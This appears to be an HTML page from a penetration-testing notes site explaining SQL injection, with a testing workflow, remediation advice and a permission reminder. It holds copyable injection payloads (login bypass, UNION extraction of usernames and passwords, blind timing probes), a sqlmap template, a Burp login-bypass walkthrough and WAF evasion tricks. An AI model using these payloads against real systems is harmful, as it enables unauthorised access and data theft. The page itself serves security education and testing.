@@ -1,0 +1,280 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<script>(function(){try{var t=localStorage.getItem("vapt_theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t);}catch(e){}})();</script>
+<title>SQL Injection (SQLi) — VAPT_Notes</title>
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg%20xmlns%3D%22http%3A//www.w3.org/2000/svg%22%20viewBox%3D%220%200%2024%2024%22%3E%3Crect%20width%3D%2224%22%20height%3D%2224%22%20rx%3D%225%22%20fill%3D%22%230c0f16%22/%3E%3Cpath%20d%3D%22M12%203l7%203v5c0%205-3.2%208.5-7%2010-3.8-1.5-7-5-7-10V6z%22%20fill%3D%22none%22%20stroke%3D%22%2335e0c2%22%20stroke-width%3D%221.8%22%20stroke-linecap%3D%22round%22%20stroke-linejoin%3D%22round%22/%3E%3Cpath%20d%3D%22M9%2012l2%202%204-4%22%20fill%3D%22none%22%20stroke%3D%22%2335e0c2%22%20stroke-width%3D%221.8%22%20stroke-linecap%3D%22round%22%20stroke-linejoin%3D%22round%22/%3E%3C/svg%3E" />
+<link rel="stylesheet" href="../../css/style.css" />
+</head>
+<body>
+  <div class="app-shell">
+    <button type="button" class="sidebar-toggle" id="sidebar-toggle-btn">&#9776; Menu</button>
+    <div class="sidebar-backdrop" id="sidebar-backdrop"></div>
+    <aside class="sidebar" id="sidebar-mount"></aside>
+
+    <main class="content">
+      <h1>SQL Injection (SQLi) <span class="status-badge full">FULL</span></h1>
+      <p class="page-meta">
+        <span class="category-chip">Web App Vulns</span>
+        Last updated: 2026-11-29
+        <span class="meta-badges"><span class="badge sev-critical"><svg class="icon"><use href="#icon-danger"></use></svg><span class="badge-label">Severity:</span> Critical</span><span class="badge diff-intermediate"><svg class="icon"><use href="#icon-difficulty"></use></svg><span class="badge-label">Difficulty:</span> Intermediate</span></span>
+      </p>
+      <aside class="simple-box">
+        <div class="simple-box-head"><svg class="icon"><use href="#icon-tip"></use></svg> In simple words</div>
+        <p class="simple-def">SQL injection means typing database commands into a form, so the website runs them by mistake.</p>
+        <div class="simple-grid">
+          <div class="simple-card analogy"><span class="simple-label">Think of it like...</span><p>A waiter passes your order to the kitchen exactly as you wrote it. If you write "one pizza, and also open the cash drawer", a careless kitchen does both.</p></div>
+          <div class="simple-card example"><span class="simple-label">Real-life example</span><p>A login form builds a database question from what you type. The attacker types a trick instead of a username. The site lets them in with no password.</p></div>
+          <div class="simple-card impact"><span class="simple-label">What can go wrong</span><p>Attackers can read, change or delete the whole database. That includes passwords and customer data.</p></div>
+        </div>
+      </aside>
+
+      <section class="section">
+        <h2>How the Attack Happens</h2>
+        <ol class="flow">
+          <li class="flow-step who-attacker"><span class="flow-who">1. Attacker</span><span class="flow-what">Types a trick into a login or search box.</span></li>
+          <li class="flow-step who-app"><span class="flow-who">2. Website</span><span class="flow-what">Puts the text straight into a database question.</span></li>
+          <li class="flow-step who-app"><span class="flow-who">3. Database</span><span class="flow-what">Obeys the extra command hidden in the text.</span></li>
+          <li class="flow-step who-attacker"><span class="flow-who">4. Result</span><span class="flow-what">The attacker reads data or logs in as admin.</span></li>
+        </ol>
+      </section>
+
+      <div class="quick-ref">
+        <div class="quick-ref-title"><svg class="icon"><use href="#icon-key"></use></svg> Remember These 4 Things</div>
+        <ul><li><svg class="icon"><use href="#icon-tip"></use></svg><span>SQLi happens when a site glues user text into a database question.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>There are four ways to attack: error-based, UNION-based, boolean-blind and time-blind. Pick one based on how much the page shows you.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>Prepared statements fix the root cause. Filters and firewalls only add extra safety.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>One weak spot can expose the whole database. Sometimes it even gives control of the server (for example with <code>xp_cmdshell</code>).</span></li></ul>
+      </div>
+
+
+      <section class="section">
+        <h2>Explanation</h2>
+        <p>
+          SQL is the language websites use to talk to a database. SQL Injection happens when a site
+          glues user text into a SQL query. The site does not use a safe method called
+          parameterization. So the attacker can change what the query does.
+        </p>
+        <p>
+          The damage depends on the site. An attacker may skip the login, steal data, or take over
+          the whole database. On some setups they can even run commands on the server. For example,
+          they can use <code>xp_cmdshell</code>, a feature of Microsoft's database.
+        </p>
+      </section>
+        <div class="callout key-takeaway">
+          <svg class="icon"><use href="#icon-key"></use></svg>
+          <div class="callout-body"><span class="callout-title">Confirm before you extract</span><p>First, send a cheap true/false pair: <code>' AND 1=1-- -</code> and <code>' AND 1=2-- -</code>. Do this before you try UNION or time-based tricks. The pair shows which type of SQLi you have. That choice decides every step after it.</p></div>
+        </div>
+
+
+      <section class="section">
+        <h2>How It Works</h2>
+        <p>There are four common types:</p>
+        <ul>
+          <li><strong>In-band (classic)</strong> &mdash; the answer comes back in the normal reply. It shows up as an error message or through a UNION query.</li>
+          <li><strong>Blind boolean-based</strong> &mdash; the page changes when your condition is true or false. But it never shows you the data directly.</li>
+          <li><strong>Blind time-based</strong> &mdash; you add a command such as <code>SLEEP()</code> or <code>WAITFOR DELAY</code>. Then you measure how long the reply takes.</li>
+          <li><strong>Out-of-band</strong> &mdash; the database sends the data to you in a separate message. It can use a DNS lookup or a web request (for example <code>UTL_HTTP</code>).</li>
+        </ul>
+      </section>
+
+      <section class="section">
+        <h2>Step-by-Step: How To Test For It</h2>
+        <ol class="workflow-steps">
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Find every input that might reach the database</span>
+              <p>Look at search boxes, filters, sort options and login fields. Also look at any ID in the link. Any place where your text could end up in a database query is a target.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Send a single quote and a number trick</span>
+              <p>Try a lone <code>'</code> in each input. Also try a number trick like <code>-1 OR 1=1</code>. Watch for three signs: a <code>500</code> error, a raw database error message, or a reply with a different size than normal.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Confirm with a true/false pair</span>
+              <p>Send a TRUE condition (<code>' OR '1'='1</code>) and a FALSE one (<code>' OR '1'='2</code>). Compare the length and content of the two replies. Do not only look at the status code. The status can stay <code>200</code> while the page quietly changes.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Try time-based if you see no difference</span>
+              <p>Send <code>' AND SLEEP(5)-- -</code> (MySQL) and time the reply. A five-second delay proves the injection is real. This works even when the page shows nothing. It is how you catch fully blind SQLi.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Only then start pulling out data</span>
+              <p>After you confirm the bug, move on to <code>UNION SELECT</code> or sqlmap. Do not start with an automatic tool. Testing by hand first shows you which type of SQLi you have. Then you do not waste time on the wrong attack.</p>
+            </div>
+          </li>
+        </ol>
+      </section>
+
+      <section class="section">
+        <h2>Example Payloads</h2>
+        <div class="code-block">
+          <div class="code-block-header"><span>Classic OR bypass</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>' OR 1=1-- -</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>UNION column count probe</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>' ORDER BY 1-- -
+' ORDER BY 2-- -
+' UNION SELECT NULL,NULL-- -</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>UNION data extraction</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>' UNION SELECT username, password FROM users-- -</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>Boolean-based blind</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>' AND 1=1-- -
+' AND 1=2-- -</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>Time-based blind (MySQL)</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>' AND SLEEP(5)-- -</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>sqlmap base template</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>sqlmap -u '&lt;TARGET_URL&gt;/endpoint?&lt;PARAM&gt;=1' --cookie='&lt;COOKIE&gt;' --data='&lt;DATA&gt;' --batch --level=2 --risk=2</code></pre>
+        </div>
+        <p>The <a href="../../workspace.html">Workspace</a> generator fills in <code>&lt;TARGET_URL&gt;</code> for you from a target string. Only test sites you have permission to test.</p>
+      </section>
+
+      <section class="section">
+        <h2>Burp Suite Walkthrough: Bypassing a Login Form</h2>
+        <p>This login form builds its SQL query by gluing in the username. A tricky username logs you in as <code>admin</code>. You never need the real password:</p>
+        <div class="burp-walkthrough">
+          <div>
+            <div class="burp-panel-header is-request"><svg class="icon"><use href="#icon-request"></use></svg> Request: login attempt with a tricky username</div>
+            <div class="code-block">
+              <div class="code-block-header"><span class="dots"><span></span><span></span><span></span></span><span>Raw request</span><button type="button" class="copy-btn">Copy</button></div>
+              <pre><code>POST /login HTTP/1.1
+Host: shop.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 29
+
+username=admin'--&amp;password=x</code></pre>
+            </div>
+            <ul class="burp-annotations">
+              <li><span class="bkey">username=admin'--</span><span class="bwhat">The server probably builds a query like <code>SELECT * FROM users WHERE username='admin'--' AND password='x'</code>. Everything after <code>--</code> turns into a comment. So the server never checks the password.</span></li>
+              <li><span class="bkey">password=x</span><span class="bwhat">This value does not matter. It gets commented out before anything compares it. That is the whole point of the trick.</span></li>
+            </ul>
+          </div>
+          <div>
+            <div class="burp-panel-header is-response"><svg class="icon"><use href="#icon-response"></use></svg> Response: logged in as admin</div>
+            <div class="code-block">
+              <div class="code-block-header"><span class="dots"><span></span><span></span><span></span></span><span>Raw response</span><button type="button" class="copy-btn">Copy</button></div>
+              <pre><code>HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+Content-Length: 1842
+Set-Cookie: session_id=newlyissuedsessiontoken
+
+&lt;div class="dashboard"&gt;Welcome admin&lt;/div&gt;</code></pre>
+            </div>
+            <ul class="burp-annotations">
+              <li><span class="bkey">200 OK + "Welcome admin"</span><span class="bwhat">A wrong password normally gives <code>401 Unauthorized</code> and a tiny error page. Here you made up a password and got a <code>200</code> and a logged-in page. That means the query broke. You did not guess right.</span></li>
+              <li><span class="bkey">Content-Length: 1842</span><span class="bwhat">A big jump in size, compared to the small 401 reply, is a useful sign by itself. This helps when the success page never says "Welcome".</span></li>
+            </ul>
+          </div>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Different On Different Tech Stacks</h2>
+        <div class="stack-grid">
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> PHP / MySQL</div>
+            <p>Old or home-made code often calls <code>mysqli_query()</code> with text glued together. Watch for the MySQL error "You have an error in your SQL syntax" in a reply. It is a strong sign the queries are not parameterized.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> Java / Spring</div>
+            <p>JPA/Hibernate is usually safe by default. But a raw <code>createQuery()</code> call with glued-in text brings the bug back. Look for <code>ORA-</code> (Oracle) or <code>SQLServerException</code> text in error replies.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> Node.js</div>
+            <p>The <code>mysql</code> and <code>mysql2</code> libraries allow two styles. A raw template-literal query is unsafe. A <code>?</code> placeholder query is safe. The unsafe pattern is <code>query('SELECT * FROM x WHERE id=' + id)</code>. The safe one is <code>query('SELECT * FROM x WHERE id=?', [id])</code>.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> WordPress</div>
+            <p>Plugins and themes often call <code>$wpdb->query()</code> with a glued-in variable. They skip <code>$wpdb->prepare()</code>. This is the most common source of SQLi in WordPress.</p>
+          </div>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Detection Tips</h2>
+        <table class="detect-table">
+          <thead><tr><th>Technique</th><th>What to look for</th></tr></thead>
+          <tbody>
+            <tr><td>Single-quote probe</td><td>Send a lone <code>'</code>. Look for a SQL error, or any change from the normal reply.</td></tr>
+            <tr><td>Timing diff</td><td>Compare the reply time of a <code>SLEEP(0)</code> payload with a <code>SLEEP(5)</code> payload.</td></tr>
+            <tr><td>Differential responses</td><td>Compare <code>AND 1=1</code> with <code>AND 1=2</code>. A change in content or length means blind injection.</td></tr>
+            <tr><td>Automated</td><td>Use <code>sqlmap</code>, <code>nuclei -tags sqli</code>, or the Burp Scanner active scan.</td></tr>
+          </tbody>
+        </table>
+      </section>
+
+      <section class="section">
+        <h2>Common WAF/Filter Bypasses</h2>
+        <p>A WAF (web application firewall) tries to block attacks. These tricks can slip past it:</p>
+        <ul>
+          <li>Break up keywords with inline comments: <code>UNI/**/ON SEL/**/ECT</code></li>
+          <li>Mix upper and lower case: <code>UnIoN SeLeCt</code></li>
+          <li>Use other kinds of space: tabs, new lines, <code>%0a</code>, or brackets instead of spaces</li>
+          <li>Encode the characters. Use URL-encoding or double encoding.</li>
+          <li>Use an equal-meaning operator: <code>OR 1 LIKE 1</code> instead of <code>OR 1=1</code></li>
+        </ul>
+      </section>
+        <div class="callout danger">
+          <svg class="icon"><use href="#icon-danger"></use></svg>
+          <div class="callout-body"><span class="callout-title">Stacked queries can escalate fast</span><p>Some databases allow stacked queries, which means several commands in one request. This is common with MSSQL and PostgreSQL drivers. One weak spot may then let you write files, list the server's folders, or run commands. Treat any confirmed SQLi as a possible full takeover. Do not treat it as only a data-reading bug.</p></div>
+        </div>
+
+
+      <section class="section">
+        <h2>Remediation Guidance</h2>
+        <ul>
+          <li>Always use parameterized queries (prepared statements). Never glue user text into SQL.</li>
+          <li>Use an ORM with safe query builders. Avoid its raw-query shortcuts on untrusted input.</li>
+          <li>Give the database account the fewest rights it needs. For example, no <code>xp_cmdshell</code> and only a few table permissions. Then a break-in does less harm.</li>
+          <li>Add WAF virtual patching as an extra layer. It never replaces parameterized queries.</li>
+        </ul>
+      </section>
+
+      <section class="section">
+        <h2>Reference Links</h2>
+        <ul class="ref-list">
+          <li><a href="https://owasp.org/www-community/attacks/SQL_Injection" target="_blank" rel="noopener">OWASP — SQL Injection</a><span class="ref-source">OWASP</span></li>
+          <li><a href="https://portswigger.net/web-security/sql-injection" target="_blank" rel="noopener">PortSwigger — SQLi Academy</a><span class="ref-source">PortSwigger</span></li>
+          <li><a href="https://nvd.nist.gov/vuln/detail/CVE-2023-34362" target="_blank" rel="noopener">CVE-2023-34362 — MOVEit Transfer unauthenticated SQL injection</a><span class="ref-source">NVD</span></li>
+        </ul>
+      </section>
+      <section class="related-pages">
+        <h2><svg class="icon"><use href="#icon-link"></use></svg> Related Pages</h2>
+        <div class="related-grid"><a class="related-card" href="auth-bypass.html"><span>Authentication Bypass</span><svg class="icon"><use href="#icon-link"></use></svg></a><a class="related-card" href="../api/rest-api-flaws.html"><span>REST API Flaws</span><svg class="icon"><use href="#icon-link"></use></svg></a><a class="related-card" href="../files/deserialization.html"><span>Insecure Deserialization</span><svg class="icon"><use href="#icon-link"></use></svg></a></div>
+      </section>
+
+      <div class="mark-understood" data-page-id="sqli">
+        <input type="checkbox" id="understood-check" />
+        <label for="understood-check">I've read this and understand how to test for SQL Injection.</label>
+      </div>
+
+    </main>
+  </div>
+
+  <script src="../../js/data.js"></script>
+  <script src="../../js/highlight.js"></script>
+  <script src="../../js/main.js"></script>
+  <script src="../../js/glossary.js"></script>
+</body>
+</html>
